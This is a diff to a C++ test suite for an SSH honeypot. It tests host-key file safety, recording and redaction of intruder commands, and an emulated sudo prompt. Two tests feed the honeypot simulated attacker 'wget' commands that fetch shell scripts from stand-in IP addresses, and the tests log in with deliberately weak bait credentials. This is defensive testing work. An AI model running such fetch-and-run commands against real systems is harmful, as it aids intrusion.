@@ -15,6 +15,8 @@
 #include <arapuca/ssh/ssh_service.hpp>
 #include <arapuca/ssh/vfs.hpp>
 
+#include "../support/accepted_socket.hpp"
+
 #include <libssh/libssh.h>
 
 #include <arpa/inet.h>
@@ -28,6 +30,8 @@
 #include <array>
 #include <chrono>
 #include <filesystem>
+#include <fstream>
+#include <optional>
 #include <string>
 #include <thread>
 #include <vector>
@@ -44,7 +48,7 @@ class Honeypot {
 public:
     /// `ssh_hostname` names the host the shell answers as; empty keeps the
     /// shipped one.
-    explicit Honeypot(const std::string& ssh_hostname = "") {
+    explicit Honeypot(const std::string& ssh_hostname = "", const std::string& credentials = "") {
         // One host key set for the whole process: generating the RSA
         // key per honeypot would add seconds to every test. The keys
         // are not what these tests vary.
@@ -64,10 +68,11 @@ public:
         config_.ssh.max_sessions = 16;
         config_.ssh.max_sessions_per_ip = 8;
 
-        auth_ = arapuca::ssh::AuthPolicy::from_yaml(R"(
+        auth_ = arapuca::ssh::AuthPolicy::from_yaml(credentials.empty() ? R"(
 credentials:
   - { username: "root", password: "123456" }
-)");
+)"
+                                                                        : credentials);
         filesystem_ =
             arapuca::ssh::Vfs::from_file(std::string(ARAPUCA_CONFIG_DIR) + "/filesystem.yaml");
         mitre_ = arapuca::enrich::MitreMapper::from_file(std::string(ARAPUCA_CONFIG_DIR) +
@@ -324,6 +329,24 @@ public:
         return out;
     }
 
+    /// Read until `needle` arrives or the budget runs out.
+    std::string read_until(const std::string& needle, std::chrono::milliseconds budget = 5000ms) {
+        std::string out;
+        const auto deadline = std::chrono::steady_clock::now() + budget;
+        std::array<char, 4096> buffer{};
+        while (out.find(needle) == std::string::npos &&
+               std::chrono::steady_clock::now() < deadline && channel_ != nullptr) {
+            const int read = ssh_channel_read_timeout(
+                channel_, buffer.data(), static_cast<std::uint32_t>(buffer.size()), 0, 100);
+            if (read > 0) {
+                out.append(buffer.data(), static_cast<std::size_t>(read));
+            } else if (read < 0) {
+                break;
+            }
+        }
+        return out;
+    }
+
 private:
     ssh_session session_;
     ssh_channel channel_ = nullptr;
@@ -342,6 +365,11 @@ TEST(SshServer, GeneratesAHostKeyOnFirstRun) {
 
     EXPECT_NO_THROW({ arapuca::ssh::SshService::ensure_host_key(path); });
     ASSERT_TRUE(std::filesystem::exists(path));
+    // Private from creation, not chmodded private after a readable
+    // window: no group or other bits on a fresh key.
+    const auto mode = std::filesystem::status(path).permissions();
+    EXPECT_EQ(std::filesystem::perms::none,
+              mode & (std::filesystem::perms::group_all | std::filesystem::perms::others_all));
 
     // A stable fingerprint across restarts matters: a changed host key makes
     // an attacker's client print a warning and the attacker leave.
@@ -368,6 +396,99 @@ TEST(SshServer, AnExistingHostKeyIsMadePrivate) {
     EXPECT_EQ(std::filesystem::perms::none,
               mode & (std::filesystem::perms::group_all | std::filesystem::perms::others_all));
     std::filesystem::remove_all(path.parent_path());
+}
+
+// A link planted where the host key will be generated is refused, not
+// written through: the key must not land in a file someone else chose.
+TEST(SshServer, APlantedHostKeyLinkIsRefused) {
+    const auto dir = std::filesystem::temp_directory_path() / "arapuca-key-planted";
+    std::filesystem::remove_all(dir);
+    std::filesystem::create_directories(dir);
+    const auto victim = dir / "victim";
+    {
+        std::ofstream out(victim);
+        out << "keep me\n";
+    }
+    std::filesystem::create_symlink(dir / "nowhere", dir / "host_key");
+    EXPECT_THROW(
+        { arapuca::ssh::SshService::ensure_host_key(dir / "host_key"); }, arapuca::ssh::SshError);
+    EXPECT_FALSE(std::filesystem::exists(dir / "nowhere"));
+    std::ifstream in(victim);
+    std::string kept;
+    std::getline(in, kept);
+    EXPECT_EQ("keep me", kept);
+    std::filesystem::remove_all(dir);
+}
+
+// A link to a regular file is refused too: accepting it chmodded the
+// target and served a key someone else chose.
+TEST(SshServer, AHostKeyLinkToARegularFileIsRefused) {
+    const auto dir = std::filesystem::temp_directory_path() / "arapuca-key-linked";
+    std::filesystem::remove_all(dir);
+    std::filesystem::create_directories(dir);
+    const auto victim = dir / "victim";
+    {
+        std::ofstream out(victim);
+        out << "attacker key material\n";
+    }
+    std::filesystem::permissions(
+        victim,
+        std::filesystem::perms::owner_read | std::filesystem::perms::owner_write |
+            std::filesystem::perms::group_read | std::filesystem::perms::others_read,
+        std::filesystem::perm_options::replace);
+    std::filesystem::create_symlink(victim, dir / "host_key");
+    EXPECT_THROW(
+        { arapuca::ssh::SshService::ensure_host_key(dir / "host_key"); }, arapuca::ssh::SshError);
+    // The target was neither chmodded nor rewritten.
+    const auto mode = std::filesystem::status(victim).permissions();
+    EXPECT_NE(std::filesystem::perms::none, mode & std::filesystem::perms::others_read);
+    std::ifstream in(victim);
+    std::string kept;
+    std::getline(in, kept);
+    EXPECT_EQ("attacker key material", kept);
+    std::filesystem::remove_all(dir);
+}
+
+// An empty key file, left by a crash between create and export, is
+// regenerated instead of being read as an existing key for ever.
+TEST(SshServer, AnEmptyHostKeyIsRegenerated) {
+    const auto dir = std::filesystem::temp_directory_path() / "arapuca-key-empty";
+    std::filesystem::remove_all(dir);
+    std::filesystem::create_directories(dir);
+    { const std::ofstream empty(dir / "host_key"); }
+    ASSERT_EQ(0U, std::filesystem::file_size(dir / "host_key"));
+
+    EXPECT_NO_THROW({ arapuca::ssh::SshService::ensure_host_key(dir / "host_key"); });
+    EXPECT_GT(std::filesystem::file_size(dir / "host_key"), 0U);
+    const auto mode = std::filesystem::status(dir / "host_key").permissions();
+    EXPECT_EQ(std::filesystem::perms::none,
+              mode & (std::filesystem::perms::group_all | std::filesystem::perms::others_all));
+    std::filesystem::remove_all(dir);
+}
+
+TEST(SshServer, AHardLinkedHostKeyIsRefusedAndConcurrentStartsAgree) {
+    const auto dir = std::filesystem::temp_directory_path() / "arapuca-key-hardlink";
+    std::filesystem::remove_all(dir);
+    std::filesystem::create_directories(dir);
+    const auto path = dir / "host_key";
+    arapuca::ssh::SshService::ensure_host_key(path);
+    std::filesystem::create_hard_link(path, dir / "other_name");
+    EXPECT_THROW({ arapuca::ssh::SshService::ensure_host_key(path); }, arapuca::ssh::SshError);
+    std::filesystem::remove_all(dir);
+
+    const auto race_dir = std::filesystem::temp_directory_path() / "arapuca-key-race";
+    std::filesystem::remove_all(race_dir);
+    std::vector<std::thread> starters;
+    starters.reserve(4);
+    for (int i = 0; i < 4; ++i) {
+        starters.emplace_back(
+            [&] { arapuca::ssh::SshService::ensure_host_key(race_dir / "host_key"); });
+    }
+    for (auto& starter : starters) {
+        starter.join();
+    }
+    EXPECT_GT(std::filesystem::file_size(race_dir / "host_key"), 0U);
+    std::filesystem::remove_all(race_dir);
 }
 
 // One connection cannot try passwords for ever: after the cap the server
@@ -747,6 +868,27 @@ TEST(SshServer, ExecRequestIsAnsweredAndRecorded) {
     EXPECT_TRUE(ends.front().detail.contains("agent_reason"));
 }
 
+// The script an exec request carries on stdin is recorded, and a token
+// in a URL inside it is redacted exactly as in the command itself.
+TEST(SshServer, ExecStdinIsRecordedWithUrlsRedacted) {
+    Honeypot honeypot;
+    {
+        Client client(honeypot.port());
+        ASSERT_TRUE(client.connect());
+        ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("root", "123456"));
+        ASSERT_TRUE(client.open_session_channel());
+        ASSERT_TRUE(client.request_exec("sh"));
+        client.write("wget http://198.51.100.9/bot.sh?token=SECRETTOKEN123\n");
+        (void)client.read_for(1000ms);
+    }
+
+    const auto commands = Honeypot::of_type(honeypot.events(), EventType::SshCommand);
+    ASSERT_FALSE(commands.empty());
+    const std::string recorded = commands.front().detail.at("stdin").get<std::string>();
+    EXPECT_EQ(std::string::npos, recorded.find("SECRETTOKEN123")) << recorded;
+    EXPECT_NE(std::string::npos, recorded.find("[redacted]")) << recorded;
+}
+
 TEST(SshServer, SessionEndCarriesAClassification) {
     Honeypot honeypot;
     {
@@ -773,6 +915,152 @@ TEST(SshServer, SessionEndCarriesAClassification) {
     EXPECT_EQ("shell", end.detail.at("channel_mode").get<std::string>());
     EXPECT_EQ("shell_exit", end.detail.at("session_end_reason").get<std::string>());
     EXPECT_FALSE(end.detail.at("agent_compatible").get<bool>());
+}
+
+// Sudo on the wire, in an interactive channel: the prompt, the
+// password with echo off, the rest of the line after it, and a held
+// pipeline sudo whose prefix output arrives before the prompt and
+// whose effects happen once.
+TEST(SshServer, SudoPromptPasswordAndPipeOnTheWire) {
+    Honeypot honeypot("", R"(
+credentials:
+  - { username: "deploy", password: "deploy" }
+)");
+    Client client(honeypot.port());
+    ASSERT_TRUE(client.connect());
+    ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("deploy", "deploy"));
+    ASSERT_TRUE(client.open_session_channel());
+    ASSERT_TRUE(client.request_shell());
+    (void)client.read_until("$ ");
+
+    client.write("echo A >> /tmp/x; echo before; sudo id | cat; echo after\r");
+    const std::string prompted = client.read_until("[sudo] password for deploy: ");
+    EXPECT_NE(std::string::npos, prompted.find("before")) << prompted;
+    EXPECT_LT(prompted.find("before"), prompted.find("[sudo]")) << prompted;
+    EXPECT_EQ(std::string::npos, prompted.find("uid=0")) << prompted;
+
+    client.write("s3cretpw\r");
+    const std::string answered = client.read_until("$ ");
+    EXPECT_NE(std::string::npos, answered.find("uid=0(root)")) << answered;
+    EXPECT_NE(std::string::npos, answered.find("after")) << answered;
+    EXPECT_EQ(std::string::npos, answered.find("before")) << answered;
+    // The password itself was not echoed back.
+    EXPECT_EQ(std::string::npos, answered.find("deploy\r\ndeploy")) << answered;
+
+    client.write("cat /tmp/x\r");
+    const std::string shown = client.read_until("$ ");
+    EXPECT_NE(std::string::npos, shown.find("\r\nA\r\n")) << shown;
+    EXPECT_EQ(std::string::npos, shown.find("A\r\nA")) << shown;
+
+    // Ctrl-C at a prompt drops the rest and keeps the prefix.
+    client.write("sudo -k; sudo whoami | cat; echo never\r");
+    (void)client.read_until("[sudo] password for deploy: ");
+    client.write("\x03");
+    const std::string interrupted = client.read_until("$ ");
+    EXPECT_EQ(std::string::npos, interrupted.find("never")) << interrupted;
+    // Echo was off at the prompt, so nothing ended the prompt line:
+    // the shell prompt starts on a fresh line, not glued to it.
+    EXPECT_TRUE(interrupted.starts_with("\r\n")) << interrupted;
+    client.write("whoami\r");
+    const std::string who = client.read_until("$ ");
+    EXPECT_NE(std::string::npos, who.find("deploy")) << who;
+    client.write("exit\r");
+    (void)client.read_for(300ms);
+    // The password line is a placeholder event, never a command.
+    const auto commands = Honeypot::of_type(honeypot.events(), EventType::SshCommand);
+    bool placeholder = false;
+    for (const auto& command : commands) {
+        const std::string recorded = command.detail.at("command").get<std::string>();
+        EXPECT_EQ(std::string::npos, recorded.find("s3cretpw")) << recorded;
+        placeholder = placeholder || recorded == "[sudo password]";
+    }
+    EXPECT_TRUE(placeholder);
+}
+
+// Echoes and prompts are a few bytes each; with Nagle on, each one waits
+// for the peer's delayed ACK, a constant ~40 ms no real sshd shows. The
+// socket the service accepted carries TCP_NODELAY.
+TEST(SshServer, AcceptedSocketHasTcpNodelay) {
+    const Honeypot honeypot;
+    EXPECT_EQ(std::optional<int>(1), arapuca::testing::accepted_tcp_nodelay(honeypot.port()));
+}
+
+// sudo in an EXIT trap runs after the session has said goodbye, when no
+// terminal is left to ask for a password. On the wire the trap is refused,
+// the session ends, and the daemon goes on serving: a second connection
+// logs in and runs a command.
+TEST(SshServer, SudoInExitTrapLeavesTheDaemonServing) {
+    const Honeypot honeypot("", R"(
+credentials:
+  - { username: "deploy", password: "deploy" }
+)");
+    {
+        Client client(honeypot.port());
+        ASSERT_TRUE(client.connect());
+        ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("deploy", "deploy"));
+        ASSERT_TRUE(client.open_session_channel());
+        ASSERT_TRUE(client.request_shell());
+        (void)client.read_until("$ ");
+        client.write("trap 'sudo id' EXIT\r");
+        (void)client.read_until("$ ");
+        client.write("exit\r");
+        const std::string goodbye = client.read_for(1000ms);
+        EXPECT_NE(std::string::npos, goodbye.find("logout")) << goodbye;
+        EXPECT_NE(std::string::npos, goodbye.find("a terminal is required")) << goodbye;
+        EXPECT_EQ(std::string::npos, goodbye.find("uid=0")) << goodbye;
+    }
+    std::this_thread::sleep_for(500ms);
+
+    Client client(honeypot.port());
+    ASSERT_TRUE(client.connect());
+    ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("deploy", "deploy"));
+    ASSERT_TRUE(client.open_session_channel());
+    ASSERT_TRUE(client.request_shell());
+    (void)client.read_until("$ ");
+    client.write("whoami\r");
+    const std::string who = client.read_until("$ ");
+    EXPECT_NE(std::string::npos, who.find("deploy")) << who;
+    client.write("exit\r");
+    (void)client.read_for(300ms);
+}
+
+// Disconnecting at a sudo prompt keeps what ran before it: the
+// prefix's /tmp file is harvested into the persona memory, so the
+// next session sees it, instead of vanishing with the held line.
+TEST(SshServer, DisconnectAtSudoPromptKeepsPrefixTmpFile) {
+    Honeypot honeypot("", R"(
+credentials:
+  - { username: "deploy", password: "deploy" }
+)");
+    {
+        Client client(honeypot.port());
+        ASSERT_TRUE(client.connect());
+        ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("deploy", "deploy"));
+        ASSERT_TRUE(client.open_session_channel());
+        ASSERT_TRUE(client.request_shell());
+        (void)client.read_until("$ ");
+        client.write(
+            "echo heldmark >> /tmp/heldmark; wget http://198.51.100.7/a.sh; "
+            "sudo id | cat\r");
+        (void)client.read_until("[sudo] password for deploy: ");
+        // The prefix URL was captured at the prompt, before any
+        // password or disconnect could lose it.
+        EXPECT_EQ(1U, honeypot.captured().size());
+    }
+    // Let the session thread notice the disconnect and finish.
+    std::this_thread::sleep_for(500ms);
+
+    Client client(honeypot.port());
+    ASSERT_TRUE(client.connect());
+    ASSERT_EQ(SSH_AUTH_SUCCESS, client.authenticate("deploy", "deploy"));
+    ASSERT_TRUE(client.open_session_channel());
+    ASSERT_TRUE(client.request_shell());
+    (void)client.read_until("$ ");
+    client.write("cat /tmp/heldmark\r");
+    const std::string shown = client.read_until("$ ");
+    EXPECT_NE(std::string::npos, shown.find("heldmark")) << shown;
+    client.write("exit\r");
+    (void)client.read_for(300ms);
 }
 
 TEST(SshServer, SeveralSessionsAtOnce) {
@@ -870,7 +1158,7 @@ TEST(SshServer, TheShellAnnouncesPort22NotTheBoundPort) {
     const std::string out = client.read_for(std::chrono::milliseconds(1000));
     EXPECT_NE(std::string::npos, out.find("10.0.3.14 22")) << out;
     EXPECT_EQ(std::string::npos, out.find(std::to_string(honeypot.port()))) << out;
-    EXPECT_NE(std::string::npos, out.find("10.0.3.14:22")) << out;
+    EXPECT_NE(std::string::npos, out.find("srv-web-03:ssh")) << out;  // bare netstat names hosts
     EXPECT_NE(std::string::npos, out.find("0E03000A:0016")) << out;
 }
 
